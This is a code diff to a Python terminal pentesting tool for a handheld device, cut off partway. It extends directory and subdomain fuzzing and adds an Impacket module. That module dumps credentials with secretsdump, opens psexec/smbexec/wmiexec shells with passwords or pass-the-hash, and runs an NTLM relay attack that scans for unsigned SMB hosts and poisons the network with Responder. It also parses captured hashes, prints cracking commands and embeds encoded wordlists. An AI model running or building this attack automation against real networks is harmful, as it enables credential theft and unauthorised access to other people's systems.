@@ -4,10 +4,10 @@ Beginner-friendly guided pentesting interface for Cardputer Zero.
 """
 import curses, subprocess, os, sys, signal, time, datetime, glob, json, threading, shutil, pty, socket, tempfile, re
 
-VERSION = "5.0.0"
+VERSION = "5.1.0"
 HOSTNAME = "CardZilla"
 LOOT_DIR = "/home/pi/loot"
-LOOT_CATS = ["wifi","wifi/scans","wifi/handshakes","wifi/deauths","nmap","recon","vuln","fuzz","ble","responder","misc"]
+LOOT_CATS = ["wifi","wifi/scans","wifi/handshakes","wifi/deauths","nmap","recon","vuln","fuzz","ble","responder","impacket","misc"]
 HISTORY_FILE = "/home/pi/.zillastrike_history.json"
 WEB_PID_FILE = "/tmp/zillawebserver.pid"
 # ── OTA Config ────────────────────────────────────────
@@ -300,9 +300,21 @@ def set_channel(mon_iface, chan):
 
 def get_my_subnet():
     try:
-        r = subprocess.run("ip route | grep 'src' | head -1 | awk '{print $1}'",
-                          shell=True, capture_output=True, text=True, timeout=5)
-        return r.stdout.strip() or "192.168.1.0/24"
+        # Get the actual subnet route (not 'default'), prefer lines with /
+        r = subprocess.run(
+            "ip route | grep -v '^default' | grep 'src' | head -1 | awk '{print $1}'",
+            shell=True, capture_output=True, text=True, timeout=5)
+        sub = r.stdout.strip()
+        if sub and '/' in sub:
+            return sub
+        # Fallback: build from our IP
+        ip = get_my_ip()
+        if ip and ip != "check 'ip a'":
+            # Assume /24
+            parts = ip.split('.')
+            if len(parts) == 4:
+                return f"{parts[0]}.{parts[1]}.{parts[2]}.0/24"
+        return "192.168.1.0/24"
     except: return "192.168.1.0/24"
 
 def get_my_ip():
@@ -1265,34 +1277,175 @@ def vulnscan_menu(stdscr):
     run_cmd(stdscr, f"nuclei -u {target}", "vuln", target, 600)
 
 # ── Fuzzing ────────────────────────────────────────────
+# Built-in 219-entry web directory wordlist (gzip+base64)
+_FUZZ_WORDLIST_B64 = (
+    "H4sIAM6TFWsC/01US7LkJhDc911aE/YNHDET4c1sfIEJBCUJNz9TIHXffrKg9cILMhOJX2UVLOYSWmxO"
+    "m99pcdk+ud7s95Qr08LOt1zvMZxOgASfWrW07L4N+Pb3j7++T3WPhL6XOJqxlkVUFSNyOVpSibqAyAE4"
+    "Ey2n2Oww+OIQHs+Ur0Tfx0E2H5h+micP8Q82+vljiY6Mbd3gaGRc9GniUo4ylZdW59/itX07/5j0J6ho"
+    "W/4VwmG4gXo7aDX22cuHhFasuYa809p9cGSNPZjs7h/6A+catpCNQjbHkoUrFsz4NeOfNM4zZcdx/Pwv"
+    "GYGAG6dGtpjEgWzNIi5HgyBeEX3Y5YwcazbVQTUzYDXC5FZyvPZ94qKHdLyZHhr4JIfYCUnUhkXgZMjG"
+    "fQmhz9k5RHMs5uWIsW0gzS3Xqn8Uf+m6Q2HGy8QSWGgzp8fJF8CXLmmnjdmRJghDEJhi7ZG2Vmivphz+"
+    "vzAF+GAT4PckuGqf0KHQkSPT0RD80Vpxoy7JR7NjUR938slqCx1l8mH8SI5fE5cxd0r13actD/j0pJmg"
+    "/xvXZAIh/SNhwa/aBGA5wV6NGw1pBubelISGRdEkHKcq+42lzZRHGGqAcWV4FblVD+OjF0sxr1q1Mbuu"
+    "3sSchvXxLTAi8UUJ+7xmqAn1/+semVFzBaWI7eYms0zG9cmoCIT0FRpafM9bANmxxSihkisiBqEcSvWn"
+    "aQzO4xqVviJcqoxp/KGlvRrkjvJBiJUDa7FVjrkp6XIfEjAujmLuFVebal5zk7lCzgCUr9jqC8YKm2oP"
+    "kK2YA+p4FAb59oaoJ7ab9Bg5+2jkq3UZPWTmZv0gojcJJ2g+7fqh4eIKiigAM6THiRWiKcMK1RgHzwWv"
+    "jj46WHzbFOH/rtxgx70jUgTfwe/wQXzsZTggl9m1BD786H7WnbxhWyS0MiCo3bcQKGRBQbdTxqeD4f1A"
+    "dHRafnIC5oB+NYh54LiivYxLPEmow40BkA2FqSB0cnKoLpg3DDq94wxkvPIXr9ruxx5Sn0HQqGvwbfPl"
+    "3Y40TcI8//SkFVeqvuAX5pTHrDWI/71yszeeNJU1p/vz112FHqUMHvdrDND0oNVitfsbyWqfxJIGAAA=")
+
+def _ensure_fuzz_wordlist():
+    """Extract built-in fuzzing wordlist if no system wordlists exist."""
+    builtin = "/tmp/zs_webdirs.txt"
+    if os.path.isfile(builtin):
+        return builtin
+    try:
+        import gzip as _gz, base64 as _b64
+        raw = _gz.decompress(_b64.b64decode(_FUZZ_WORDLIST_B64))
+        with open(builtin, 'wb') as f:
+            f.write(raw)
+        return builtin
+    except:
+        return None
+
 def fuzz_menu(stdscr):
     global HISTORY
-    # Find available wordlists
-    wl_paths = glob.glob("/usr/share/wordlists/**/*.txt", recursive=True)
-    wl_short = [(os.path.basename(w), w) for w in sorted(wl_paths)[:20]] if wl_paths else [("common.txt", "/usr/share/wordlists/dirb/common.txt")]
-
     action = pick_list(stdscr, "Fuzzing", [
-        ("ffuf Directory Fuzz", "ffuf"),
-        ("Gobuster Directory", "gobdir"),
-        ("Gobuster DNS", "gobdns"),
+        ("ffuf — Dir/File Fuzz", "ffuf"),
+        ("ffuf — Subdomain Fuzz", "ffuf_vhost"),
+        ("Gobuster — Dir Scan", "gobdir"),
+        ("Gobuster — DNS Subdomain", "gobdns"),
+        ("Gobuster — VHost Scan", "gobvhost"),
+        ("Install Wordlists", "install_wl"),
     ])
     if not action: return
-    target = get_input(stdscr, "URL" + (" (use FUZZ keyword)" if action=="ffuf" else ""))
-    if not target: return
-    add_history(HISTORY, "urls", target)
-    # Pick wordlist
-    wl = pick_list(stdscr, "Pick Wordlist", wl_short)
-    if not wl: wl = "/usr/share/wordlists/dirb/common.txt"
-    # Verify wordlist exists
-    if not os.path.isfile(wl):
-        show_msg(stdscr, f"Wordlist not found: {os.path.basename(wl)}", 7)
+
+    # ── Install wordlists option ──
+    if action == "install_wl":
+        curses.endwin()
+        plog("blue", "\n[*] Installing wordlists (dirb + seclists-small)...")
+        plog("yellow", "[*] This may take a few minutes...\n")
+        try:
+            subprocess.run("sudo apt install -y dirb 2>&1 | tail -5",
+                           shell=True, timeout=120)
+            plog("green", "[+] dirb wordlists installed")
+        except Exception as e:
+            plog("red", f"[!] Install error: {e}")
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
         return
-    cmds = {
-        "ffuf": f"ffuf -u {target} -w {wl} -mc all -fc 404 -t 10",
-        "gobdir": f"gobuster dir -u {target} -w {wl} -t 10",
-        "gobdns": f"gobuster dns -d {target} -w {wl} -t 10",
-    }
-    run_cmd(stdscr, cmds[action], "fuzz", target, 300)
+
+    # ── Check tool installed ──
+    tool_name = "ffuf" if action.startswith("ffuf") else "gobuster"
+    if not shutil.which(tool_name):
+        curses.endwin()
+        plog("red", f"\n[!] {tool_name} not found!")
+        plog("blue", f"    sudo apt install {tool_name}")
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+        return
+
+    # ── Get target ──
+    if action == "gobdns":
+        prompt = "Domain (e.g. example.com)"
+    elif action in ("ffuf_vhost", "gobvhost"):
+        prompt = "URL (e.g. http://10.0.0.1)"
+    else:
+        prompt = "URL (e.g. http://10.0.0.1)"
+    target = get_input(stdscr, prompt)
+    if not target: return
+    target = target.strip()
+    # Auto-add http:// if missing for URL-based modes
+    if action not in ("gobdns",) and not target.startswith("http"):
+        target = f"http://{target}"
+    add_history(HISTORY, "urls", target)
+
+    # ── Discover wordlists ──
+    wl_opts = []
+    # Always offer built-in first
+    builtin_wl = _ensure_fuzz_wordlist()
+    if builtin_wl:
+        wl_opts.append(("Built-in (219 common paths)", builtin_wl))
+    # Search for system wordlists
+    wl_search = [
+        "/usr/share/wordlists/dirb",
+        "/usr/share/wordlists/dirbuster",
+        "/usr/share/wordlists/seclists",
+        "/usr/share/wordlists",
+    ]
+    seen = set()
+    for d in wl_search:
+        if os.path.isdir(d):
+            for f in sorted(os.listdir(d)):
+                fp = os.path.join(d, f)
+                if f.endswith(".txt") and os.path.isfile(fp) and f not in seen:
+                    seen.add(f)
+                    label = f"{os.path.basename(d)}/{f}"
+                    wl_opts.append((label, fp))
+    # Cap for small screen
+    wl_opts = wl_opts[:20]
+
+    wl = pick_list(stdscr, "Wordlist", wl_opts)
+    if not wl: return
+    if not os.path.isfile(wl):
+        show_msg(stdscr, f"Wordlist not found!", 7)
+        return
+
+    # ── Pick extensions for dir fuzzing ──
+    extensions = ""
+    if action in ("ffuf", "gobdir"):
+        ext_choice = pick_list(stdscr, "File Extensions", [
+            ("Web (.php,.html,.txt,.js)", ".php,.html,.txt,.js"),
+            ("Backup (.bak,.old,.zip,.gz)", ".bak,.old,.zip,.gz"),
+            ("API (.json,.xml,.yaml)", ".json,.xml,.yaml"),
+            ("None (dirs only)", "none"),
+        ])
+        if not ext_choice: return
+        if ext_choice != "none":
+            extensions = ext_choice
+
+    # ── Filter codes for ffuf ──
+    fc = "404"
+    if action.startswith("ffuf"):
+        fc_choice = pick_list(stdscr, "Filter Response Codes", [
+            ("Hide 404 only", "404"),
+            ("Hide 404,403", "404,403"),
+            ("Hide 404,403,500", "404,403,500"),
+            ("Show ALL codes", "none"),
+        ])
+        if not fc_choice: return
+        if fc_choice == "none":
+            fc = ""
+
+    # ── Build command ──
+    if action == "ffuf":
+        fuzz_url = target if "FUZZ" in target else f"{target.rstrip('/')}/FUZZ"
+        cmd = f"ffuf -u {fuzz_url} -w {wl} -t 10 -c"
+        if fc:
+            cmd += f" -fc {fc}"
+        if extensions:
+            cmd += f" -e {extensions}"
+    elif action == "ffuf_vhost":
+        # Extract hostname from URL
+        try:
+            host = target.split('//')[1].split('/')[0].split(':')[0]
+        except:
+            host = target
+        cmd = f"ffuf -u {target} -w {wl} -H 'Host: FUZZ.{host}' -t 10 -c"
+        if fc:
+            cmd += f" -fc {fc}"
+    elif action == "gobdir":
+        cmd = f"gobuster dir -u {target} -w {wl} -t 10 --no-error -q"
+        if extensions:
+            cmd += f" -x {extensions}"
+    elif action == "gobdns":
+        cmd = f"gobuster dns -d {target} -w {wl} -t 10 --no-error -q"
+    elif action == "gobvhost":
+        cmd = f"gobuster vhost -u {target} -w {wl} -t 10 --no-error -q"
+
+    run_cmd(stdscr, cmd, "fuzz", target, 300)
 
 # ── Network Utils ──────────────────────────────────────
 def network_menu(stdscr):
@@ -2831,6 +2984,860 @@ def radar_menu(stdscr):
                     radar_live(stdscr, port); break
             elif k in (27, ord('z')): return
 
+# ── Impacket ──────────────────────────────────────────
+def impacket_menu(stdscr):
+    """Impacket post-exploitation — chains with Responder hashes.
+    SecretsDump, PsExec, SmbExec, WmiExec, NTLM Relay."""
+
+    IMPACKET_DIR = "/opt/impacket"
+    RESPONDER_LOOT = f"{LOOT_DIR}/responder"
+
+    def plog(color, msg):
+        colors = {"red": "31", "green": "32", "blue": "34", "yellow": "33", "cyan": "36", "white": "37"}
+        c = colors.get(color, "37")
+        print(f"\033[1;{c}m{msg}\033[0m")
+        sys.stdout.flush()
+
+    def check_install():
+        for tool in ["secretsdump.py", "psexec.py", "smbexec.py", "wmiexec.py", "ntlmrelayx.py"]:
+            for path in [f"/usr/bin/{tool}", f"/usr/local/bin/{tool}", f"{IMPACKET_DIR}/examples/{tool}"]:
+                if os.path.isfile(path):
+                    return True
+        return False
+
+    def find_tool(name):
+        for path in [f"/usr/bin/{name}", f"/usr/local/bin/{name}", f"{IMPACKET_DIR}/examples/{name}"]:
+            if os.path.isfile(path):
+                return path
+        try:
+            r = subprocess.run(f"which {name} 2>/dev/null", shell=True,
+                             capture_output=True, text=True, timeout=5)
+            if r.returncode == 0 and r.stdout.strip():
+                return r.stdout.strip()
+        except: pass
+        return None
+
+    def install_impacket():
+        plog("yellow", "[*] Installing Impacket...")
+        try:
+            if not os.path.isdir(IMPACKET_DIR):
+                r = subprocess.run(
+                    ["sudo", "git", "clone", "https://github.com/fortra/impacket", IMPACKET_DIR],
+                    capture_output=True, text=True, timeout=180)
+                if r.returncode != 0:
+                    plog("red", f"[!] Clone failed: {r.stderr[:100]}")
+                    return False
+            plog("blue", "[*] Installing Python deps...")
+            r = subprocess.run(
+                f"cd {IMPACKET_DIR} && sudo pip install . --break-system-packages 2>&1 | tail -5",
+                shell=True, capture_output=True, text=True, timeout=600)
+            if r.returncode != 0:
+                plog("yellow", "[*] Retrying with SD card temp dir...")
+                os.makedirs("/home/pi/tmp", exist_ok=True)
+                r = subprocess.run(
+                    f"cd {IMPACKET_DIR} && TMPDIR=/home/pi/tmp sudo pip install . --break-system-packages 2>&1 | tail -5",
+                    shell=True, capture_output=True, text=True, timeout=600)
+            if find_tool("secretsdump.py"):
+                plog("green", "[+] Impacket installed!")
+                return True
+            plog("red", "[!] Install completed but tools not found")
+            return False
+        except subprocess.TimeoutExpired:
+            plog("red", "[!] Install timed out (Pi Zero is slow)")
+            return False
+        except Exception as e:
+            plog("red", f"[!] Install error: {e}")
+            return False
+
+    def parse_responder_hashes():
+        """Scan Responder loot dirs for NTLMv2/v1 hashes."""
+        hashes = []
+        if not os.path.isdir(RESPONDER_LOOT):
+            return hashes
+        seen = set()
+        for session in sorted(os.listdir(RESPONDER_LOOT), reverse=True):
+            sp = os.path.join(RESPONDER_LOOT, session)
+            if not os.path.isdir(sp): continue
+            for fname in os.listdir(sp):
+                fpath = os.path.join(sp, fname)
+                if not fname.endswith(".txt"): continue
+                if fname.startswith("Analyzer") or fname == "responder_console.log":
+                    continue
+                try:
+                    with open(fpath) as f:
+                        for line in f:
+                            line = line.strip()
+                            if not line or '::' not in line: continue
+                            parts = line.split('::')
+                            if len(parts) >= 2:
+                                user = parts[0]
+                                rest = parts[1].split(':')
+                                domain = rest[0] if rest else ""
+                                ip = ""
+                                if "-SSP-" in fname:
+                                    ip = fname.split("-SSP-")[-1].replace(".txt","")
+                                key = f"{user}::{domain}::{ip}"
+                                if key not in seen:
+                                    seen.add(key)
+                                    htype = "NTLMv2" if "NTLMv2" in fname else "NTLMv1" if "NTLMv1" in fname else "NTLM"
+                                    hashes.append({
+                                        "user": user, "domain": domain,
+                                        "ip": ip, "hash_line": line,
+                                        "source_file": fpath,
+                                        "session": session, "hash_type": htype,
+                                    })
+                except: continue
+        return hashes
+
+    def pick_hash(stdscr):
+        hashes = parse_responder_hashes()
+        if not hashes:
+            show_msg(stdscr, "No Responder hashes — run Responder first!", 7)
+            return None
+        items = []
+        for h in hashes:
+            label = f"{h['domain']}\\{h['user']} @ {h['ip']} ({h['hash_type']})"
+            items.append((label, h))
+        return pick_list(stdscr, "Pick Captured Hash", items)
+
+    def get_cred_source(stdscr, title="Credential Source"):
+        return pick_list(stdscr, title, [
+            ("From Responder Hashes", "responder"),
+            ("Manual (user:pass)", "manual"),
+            ("Pass-the-Hash (NTLM)", "pth"),
+        ])
+
+    def gather_creds(stdscr, source):
+        """Returns (cred_str, target_ip, pth_hash) or (None,None,None).
+        cred_str is always DOMAIN/user:pw (no trailing @).
+        For PTH, cred_str is DOMAIN/user and pth_hash is set."""
+        target_ip = ""
+        cred_str = ""
+        pth_hash = ""
+        if source == "responder":
+            h = pick_hash(stdscr)
+            if not h: return None, None, None
+            target_ip = h["ip"]
+            pw = get_input(stdscr, f"Cracked pass for {h['domain']}\\{h['user']}")
+            if not pw: return None, None, None
+            dom = h['domain'] if h['domain'] else "."
+            cred_str = f"{dom}/{h['user']}:{pw}"
+        elif source == "manual":
+            domain = get_input(stdscr, "Domain", default=".")
+            user = get_input(stdscr, "Username")
+            if not user: return None, None, None
+            pw = get_input(stdscr, "Password")
+            if not pw: return None, None, None
+            cred_str = f"{domain}/{user}:{pw}"
+        elif source == "pth":
+            domain = get_input(stdscr, "Domain", default=".")
+            user = get_input(stdscr, "Username")
+            if not user: return None, None, None
+            pth_hash = get_input(stdscr, "NTLM Hash (LM:NT or NT)")
+            if not pth_hash: return None, None, None
+            cred_str = f"{domain}/{user}"
+        if not target_ip:
+            target_ip = get_input(stdscr, "Target IP")
+        if not target_ip: return None, None, None
+        return cred_str, target_ip, pth_hash
+
+    # ── secretsdump ──
+    def imp_secretsdump(stdscr):
+        source = get_cred_source(stdscr, "SecretsDump — Credential Source")
+        if not source: return
+        tool = find_tool("secretsdump.py")
+        if not tool: show_msg(stdscr, "secretsdump.py not found!", 7); return
+        cred_str, target_ip, pth_hash = gather_creds(stdscr, source)
+        if not cred_str: return
+        ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+        outfile = f"{LOOT_DIR}/impacket/secretsdump_{target_ip}_{ts}.txt"
+        if pth_hash:
+            cmd = f"python3 {tool} -hashes {pth_hash} {cred_str}@{target_ip} 2>&1 | tee {outfile}"
+        else:
+            cmd = f"python3 {tool} {cred_str}@{target_ip} 2>&1 | tee {outfile}"
+        curses.endwin()
+        plog("red", "\n  ╔═══════════════════════════════╗")
+        plog("red", "  ║   SecretsDump                 ║")
+        plog("red", "  ╚═══════════════════════════════╝")
+        plog("blue", f"  Target : {target_ip}")
+        plog("blue", f"  Output : {outfile}")
+        plog("yellow", "\n[*] Dumping secrets...\n")
+        try: subprocess.run(cmd, shell=True, timeout=120)
+        except subprocess.TimeoutExpired: plog("yellow", "\n[!] Timed out")
+        except KeyboardInterrupt: plog("yellow", "\n[Stopped]")
+        try:
+            if os.path.exists(outfile) and os.path.getsize(outfile) == 0:
+                os.remove(outfile)
+        except: pass
+        plog("green", "\n[+] Done")
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+
+    # ── psexec / smbexec / wmiexec ──
+    def imp_exec(stdscr, exec_type="psexec"):
+        tool_map = {"psexec":"psexec.py","smbexec":"smbexec.py","wmiexec":"wmiexec.py"}
+        tool = find_tool(tool_map[exec_type])
+        if not tool: show_msg(stdscr, f"{tool_map[exec_type]} not found!", 7); return
+        source = get_cred_source(stdscr, f"{exec_type.upper()} — Credentials")
+        if not source: return
+        cred_str, target_ip, pth_hash = gather_creds(stdscr, source)
+        if not cred_str: return
+        if pth_hash:
+            cmd = f"python3 {tool} -hashes {pth_hash} {cred_str}@{target_ip}"
+        else:
+            cmd = f"python3 {tool} {cred_str}@{target_ip}"
+        curses.endwin()
+        plog("red", f"\n  ╔═══════════════════════════════╗")
+        plog("red", f"  ║   {exec_type.upper().ljust(28)}║")
+        plog("red", f"  ╚═══════════════════════════════╝")
+        plog("blue", f"  Target : {target_ip}")
+        plog("yellow", f"\n[*] Getting shell via {exec_type}...\n")
+        try: pty.spawn(["bash", "-c", cmd])
+        except KeyboardInterrupt: plog("yellow", "\n[Stopped]")
+        except OSError: pass
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+
+    # ── ntlmrelayx ──
+    def _responder_conf_toggle(disable=True):
+        """Toggle SMB and HTTP servers in Responder.conf for relay mode."""
+        RESP_DIR = "/opt/responder"
+        conf_paths = [
+            f"{RESP_DIR}/Responder.conf",
+            "/etc/responder/Responder.conf",
+            "/usr/share/responder/Responder.conf",
+        ]
+        conf = None
+        for p in conf_paths:
+            if os.path.isfile(p):
+                conf = p; break
+        if not conf:
+            return False
+        try:
+            with open(conf) as f:
+                txt = f.read()
+            if disable:
+                txt = re.sub(r'(?m)^(\s*SMB\s*=\s*)On', r'\1Off', txt)
+                txt = re.sub(r'(?m)^(\s*HTTP\s*=\s*)On', r'\1Off', txt)
+            else:
+                txt = re.sub(r'(?m)^(\s*SMB\s*=\s*)Off', r'\1On', txt)
+                txt = re.sub(r'(?m)^(\s*HTTP\s*=\s*)Off', r'\1On', txt)
+            with open(conf, 'w') as f:
+                f.write(txt)
+            return True
+        except:
+            # Try with sudo
+            try:
+                if disable:
+                    subprocess.run(f"sudo sed -i 's/^SMB = On/SMB = Off/' {conf}", shell=True, timeout=5)
+                    subprocess.run(f"sudo sed -i 's/^HTTP = On/HTTP = Off/' {conf}", shell=True, timeout=5)
+                else:
+                    subprocess.run(f"sudo sed -i 's/^SMB = Off/SMB = On/' {conf}", shell=True, timeout=5)
+                    subprocess.run(f"sudo sed -i 's/^HTTP = Off/HTTP = On/' {conf}", shell=True, timeout=5)
+                return True
+            except:
+                return False
+
+    def imp_relay(stdscr):
+        tool = find_tool("ntlmrelayx.py")
+        if not tool: show_msg(stdscr, "ntlmrelayx.py not found!", 7); return
+
+        # ── Pick interface for Responder ──
+        iface = pick_list(stdscr, "Relay — Network Interface", [
+            ("wlan0 (WiFi)", "wlan0"),
+            ("eth0 (Ethernet)", "eth0"),
+            ("wlan1 (USB WiFi)", "wlan1"),
+        ])
+        if not iface: return
+
+        # ── Pick target mode ──
+        mode = pick_list(stdscr, "Relay — Target", [
+            ("Auto-Find Targets (SMB sign scan)", "auto"),
+            ("Manual Target", "manual"),
+            ("Target List File", "file"),
+        ])
+        if not mode: return
+        ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+        outdir = f"{LOOT_DIR}/impacket/relay_{ts}"
+        os.makedirs(outdir, exist_ok=True)
+        targets_arg = ""
+        if mode == "auto":
+            curses.endwin()
+            subnet = get_my_subnet()
+            plog("blue", f"\n[*] Scanning {subnet} for SMB signing disabled...")
+            nmap_path = shutil.which("nmap")
+            if not nmap_path:
+                plog("red", "[!] nmap not installed! Install with:")
+                plog("blue", "    sudo apt install nmap")
+                print("\nPress any key...")
+                wait_key()
+                stdscr.refresh(); curses.doupdate()
+                return
+            targets_file = f"{outdir}/relay_targets.txt"
+            try:
+                nmap_cmd = f"nmap --open -p 445 --script smb2-security-mode {subnet}"
+                plog("blue", f"[*] Running: {nmap_cmd}")
+                r = subprocess.run(
+                    nmap_cmd,
+                    shell=True, capture_output=True, text=True, timeout=180)
+                nmap_out = r.stdout
+                hosts = []
+                current_host = None
+                for line in nmap_out.split('\n'):
+                    if 'Nmap scan report for' in line:
+                        parts = line.split()
+                        ip = parts[-1].strip('()')
+                        current_host = ip
+                    elif current_host and ('not required' in line.lower()
+                            or 'signing is disabled' in line.lower()
+                            or 'signing enabled but not required' in line.lower()
+                            or ('message_signing' in line.lower() and 'disabled' in line.lower())):
+                        if current_host not in hosts:
+                            hosts.append(current_host)
+                if not hosts:
+                    plog("yellow", "[!] No targets with SMB signing disabled")
+                    plog("yellow", f"    Subnet scanned: {subnet}")
+                    plog("yellow", f"    nmap exit code: {r.returncode}")
+                    for line in nmap_out.split('\n'):
+                        ls = line.strip()
+                        if ls and ('signing' in ls.lower() or 'nmap scan report' in ls.lower()
+                                   or 'host' in ls.lower() or '445' in ls):
+                            plog("cyan", f"    {ls}")
+                    if not nmap_out.strip():
+                        plog("red", "    (nmap produced no output)")
+                    print("\nPress any key...")
+                    wait_key()
+                    stdscr.refresh(); curses.doupdate()
+                    return
+                with open(targets_file, 'w') as f:
+                    for h in hosts: f.write(h+'\n')
+                plog("green", f"[+] Found {len(hosts)} relay target(s):")
+                for h in hosts: plog("green", f"    {h}")
+                targets_arg = f"-tf {targets_file}"
+            except subprocess.TimeoutExpired:
+                plog("red", "[!] Scan timed out")
+                print("\nPress any key...")
+                wait_key()
+                stdscr.refresh(); curses.doupdate()
+                return
+        elif mode == "manual":
+            tip = get_input(stdscr, "Target IP to relay to")
+            if not tip: return
+            curses.endwin()
+            targets_arg = f"-t smb://{tip}"
+        elif mode == "file":
+            tf = get_input(stdscr, "Path to targets file")
+            if not tf: return
+            tf = tf.strip()
+            ip_like = all(c in '0123456789.' for c in tf) and tf.count('.') == 3
+            if ip_like:
+                curses.endwin()
+                plog("yellow", f"[*] '{tf}' looks like an IP, using as manual target")
+                targets_arg = f"-t smb://{tf}"
+            elif not os.path.isfile(tf):
+                show_msg(stdscr, f"File not found: {tf}", 7); return
+            else:
+                curses.endwin()
+                targets_arg = f"-tf {tf}"
+        if mode != "auto":
+            curses.endwin()
+
+        # ── Configure Responder for relay (disable SMB+HTTP servers) ──
+        RESP_DIR = "/opt/responder"
+        resp_script = f"{RESP_DIR}/Responder.py"
+        resp_proc = None
+        if os.path.isfile(resp_script):
+            plog("blue", "[*] Configuring Responder for relay mode...")
+            plog("blue", "    (disabling SMB+HTTP servers in Responder.conf)")
+            if _responder_conf_toggle(disable=True):
+                plog("green", "[+] Responder.conf updated (SMB=Off, HTTP=Off)")
+            else:
+                plog("yellow", "[!] Could not modify Responder.conf — check manually")
+            # Start Responder in background
+            resp_log = f"{outdir}/responder_bg.log"
+            resp_cmd = ["sudo", "python3", resp_script, "-I", iface, "-d", "-w", "-v"]
+            plog("blue", f"[*] Starting Responder in background on {iface}...")
+            try:
+                resp_logf = open(resp_log, 'w')
+                resp_proc = subprocess.Popen(
+                    resp_cmd, stdout=resp_logf, stderr=subprocess.STDOUT,
+                    preexec_fn=os.setsid)
+                time.sleep(2)  # Give Responder time to start
+                if resp_proc.poll() is None:
+                    plog("green", f"[+] Responder running (PID {resp_proc.pid})")
+                else:
+                    plog("yellow", "[!] Responder exited early — check log")
+                    resp_proc = None
+            except Exception as e:
+                plog("yellow", f"[!] Could not start Responder: {e}")
+                resp_proc = None
+        else:
+            plog("yellow", "[!] Responder not found at /opt/responder")
+            plog("yellow", "    ntlmrelayx will run without poisoning")
+            plog("yellow", "    (you'll need to trigger auth manually)")
+
+        # ── Run ntlmrelayx ──
+        cmd = f"python3 {tool} {targets_arg} -smb2support -of {outdir}/hashes -l {outdir}"
+        plog("red", "\n  ╔═══════════════════════════════╗")
+        plog("red", "  ║   NTLM Relay Attack           ║")
+        plog("red", "  ╚═══════════════════════════════╝")
+        plog("blue", f"  Interface : {iface}")
+        plog("blue", f"  Targets   : {targets_arg}")
+        plog("blue", f"  Responder : {'Running (PID '+str(resp_proc.pid)+')' if resp_proc else 'Not running'}")
+        plog("blue", f"  Output    : {outdir}")
+        plog("yellow", "\n[*] Responder is poisoning the network")
+        plog("yellow", "[*] ntlmrelayx is waiting to relay auth")
+        plog("yellow", "[*] Ctrl+C to stop both\n")
+        try: pty.spawn(["bash", "-c", cmd])
+        except KeyboardInterrupt: plog("blue", "\n[*] Stopping relay...")
+        except OSError: pass
+
+        # ── Cleanup: stop Responder, restore config ──
+        if resp_proc and resp_proc.poll() is None:
+            plog("blue", "[*] Stopping Responder...")
+            try:
+                os.killpg(os.getpgid(resp_proc.pid), signal.SIGTERM)
+                resp_proc.wait(timeout=5)
+            except:
+                try: os.killpg(os.getpgid(resp_proc.pid), signal.SIGKILL)
+                except: pass
+            plog("green", "[+] Responder stopped")
+        # Restore Responder.conf (re-enable SMB+HTTP)
+        if os.path.isfile(resp_script):
+            _responder_conf_toggle(disable=False)
+            plog("blue", "[*] Responder.conf restored (SMB=On, HTTP=On)")
+
+        # ── Show loot ──
+        relay_loot = os.listdir(outdir)
+        if len(relay_loot) > 1:
+            plog("green", f"\n[+] Relay loot in {outdir}:")
+            for f in relay_loot: plog("green", f"    {f}")
+        else:
+            plog("yellow", "\n[*] No hashes relayed this session")
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+
+    # ── View Hashes ──
+    def imp_view_hashes(stdscr):
+        hashes = parse_responder_hashes()
+        if not hashes:
+            show_msg(stdscr, "No Responder hashes found", 7); return
+        items = []
+        for h in hashes:
+            label = f"{h['domain']}\\{h['user']} @ {h['ip']} [{h['hash_type']}]"
+            items.append((label, h))
+        sel = pick_list(stdscr, f"Captured Hashes ({len(hashes)})", items)
+        if not sel: return
+        curses.endwin()
+        plog("red", "\n  ── Hash Detail ──")
+        plog("blue", f"  User    : {sel['domain']}\\{sel['user']}")
+        plog("blue", f"  Target  : {sel['ip']}")
+        plog("blue", f"  Type    : {sel['hash_type']}")
+        plog("blue", f"  Session : {sel['session']}")
+        plog("blue", f"  Source  : {sel['source_file']}")
+        plog("yellow", f"\n  Full Hash:")
+        hl = sel['hash_line']
+        while hl:
+            print(f"    {hl[:70]}")
+            hl = hl[70:]
+        plog("yellow", f"\n  Crack with:")
+        plog("blue", f"    hashcat -m 5600 hash.txt wordlist.txt")
+        plog("blue", f"    john --format=netntlmv2 hash.txt")
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+
+    # ── Quick Crack ──
+    BUILTIN_WORDLIST = "/usr/share/wordlists/rockyou.txt"
+    SMALL_WORDLIST = f"{LOOT_DIR}/impacket/.zilla_quickcrack.txt"
+    CRACKED_CACHE = f"{LOOT_DIR}/impacket/.cracked_creds.json"
+
+    # 579 common passwords — gzip+base64 compressed
+    _WORDLIST_B64 = (
+        "H4sIAGaIFWsC/01XTXPkuA29419MZZJDTk31h+2bJzO1m52q2fGunXIqh1RREluiWyJlkmq5/ev3AZTUlt0kKJEgAQIPgCq2u/2B"
+        "Bh3j5ENNSsY3t3crlYnrh81CSk+67q1jEv/0OpmQLqTLikdKnpW3IvVaTFuzC2Q7fzYXP9JGnnkdr3nXr6qY4hvVQTfeURxdbK0z"
+        "NATrKhMjdSb1Blse9rttoaj37mQuVNwc9tjxVb/LarDij5nvaP0ARoMJvXakY31s2pdTRymMMTmvaDJd5XtDvY7JBGpN13mqWh06"
+        "a6j2Tnc1db7BpqWOptRdR7HVtZ+ybBvo7XDHf3T0Psn3UifeLJmYZBKdbNeBt66yEJCfeos9TEcvUA7m8n6QJGjXYGI55rP4isVr"
+        "jA+NoeixHExiyzNTO7oaw+/GOXvkyaPjNcMY44WiqYJJpN/lSqKHSNrVwWjsF9tRs4DYCWJPrU7mjIVQwjAKBzNAWwSJ+Sit7nt0"
+        "0XY8KUuu5PZZv6R18G63XdUItet3voSYdJh0iNArFtrqRM5WvoPgBpp1dHK2aRN2DWeTEqQbdDhdoDrL0h01uDkyusEK6MJAfZGV"
+        "VGOBkbPqV3THozFUes9HZIG6SMk2PLfGRehIFw0LMRFzoCbDZ2g9v5/sO5jhcClYHFb3Edv1Gnam6WjZ6hqq+NjQYolbqVqqdLTO"
